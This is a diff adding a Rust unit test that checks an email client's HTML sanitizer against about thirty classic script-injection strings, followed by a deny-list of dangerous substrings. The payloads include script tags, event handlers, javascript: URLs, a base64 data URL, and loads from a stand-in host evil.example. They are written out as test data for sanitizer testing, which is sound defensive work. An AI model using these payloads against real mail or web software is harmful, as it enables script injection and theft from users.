@@ -192,3 +192,91 @@ fn importers_survive_damaged_input() {
         let _ = crate::autoconfig::parse(&text(&v), "ann@example.org");
     }
 }
+
+/// Well-known script-injection forms for HTML mail (the usual cheat-sheet
+/// ones): none may survive `sanitize_html` as something a viewer could run or
+/// that loads a page. The test lists what is left so a human can read it.
+///
+/// Left out on purpose, because `sanitize_html` keeps them and the viewer is
+/// what makes them harmless: a `<meta>` without its `http-equiv` (does
+/// nothing), `<style>` with `@import`, and inline `url(javascript:)`,
+/// `expression()` and `behavior:` (old Internet Explorer features). The
+/// viewer has no script engine, and its resource loader (`remote.rs`,
+/// `LimitedImageProvider`) answers only `data:image/` URLs until the person
+/// allows remote content, so a stylesheet or image URL in CSS is blocked too.
+#[test]
+fn known_script_injection_forms_do_not_survive_sanitizing() {
+    let vectors = [
+        "<script>alert(1)</script>",
+        "<SCRIPT SRC=//evil.example/x.js></SCRIPT>",
+        "<img src=x onerror=alert(1)>",
+        "<IMG SRC=\"javascript:alert(1)\">",
+        "<img src=\"  jav&#x09;ascript:alert(1)\">",
+        "<a href=\"javascript:alert(1)\">x</a>",
+        "<a href=\"JaVaScRiPt:alert(1)\">x</a>",
+        "<a href=\"&#106;avascript:alert(1)\">x</a>",
+        "<a href=\"vbscript:msgbox(1)\">x</a>",
+        "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">x</a>",
+        "<body onload=alert(1)>",
+        "<svg onload=alert(1)>",
+        "<svg><script>alert(1)</script></svg>",
+        "<iframe src=\"https://evil.example\"></iframe>",
+        "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>",
+        "<object data=\"https://evil.example/x.swf\"></object>",
+        "<embed src=\"https://evil.example/x.swf\">",
+        "<base href=\"https://evil.example/\">",
+        "<link rel=stylesheet href=\"https://evil.example/x.css\">",
+        "<form action=\"https://evil.example\"><input name=p></form>",
+        "<input onfocus=alert(1) autofocus>",
+        "<details open ontoggle=alert(1)>",
+        "<math><mtext><script>alert(1)</script></mtext></math>",
+        "<img src=\"x\" onerror=\"&#97;lert(1)\">",
+        "<a href=\"https://ok.example\" onclick=\"alert(1)\">x</a>",
+        "<!--[if gte IE 4]><script>alert(1)</script><![endif]-->",
+        "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",
+        "<video><source onerror=alert(1)></video>",
+        "<button formaction=\"javascript:alert(1)\">x</button>",
+        "<img src=\"https://tracker.example/pixel.gif\">",
+    ];
+    let mut survivors = Vec::new();
+    for vector in vectors {
+        let clean = crate::mime::sanitize_html(vector).to_lowercase();
+        let squashed: String = clean.chars().filter(|c| !c.is_whitespace()).collect();
+        for needle in [
+            "<script",
+            "onerror",
+            "onload",
+            "onclick",
+            "onfocus",
+            "ontoggle",
+            "javascript:",
+            "vbscript:",
+            "data:text/html",
+            "<iframe",
+            "<object",
+            "<embed",
+            "expression(",
+            "srcdoc",
+            "http-equiv",
+            "<base",
+            "<link",
+            "@import",
+            "behavior:",
+            "<form",
+            "<input",
+            "<button",
+            "formaction",
+            "evil.example",
+        ] {
+            if squashed.contains(needle) {
+                survivors.push(format!("{vector}  =>  {clean}  (has {needle})"));
+                break;
+            }
+        }
+    }
+    assert!(
+        survivors.is_empty(),
+        "forms that survived:\n{}",
+        survivors.join("\n")
+    );
+}
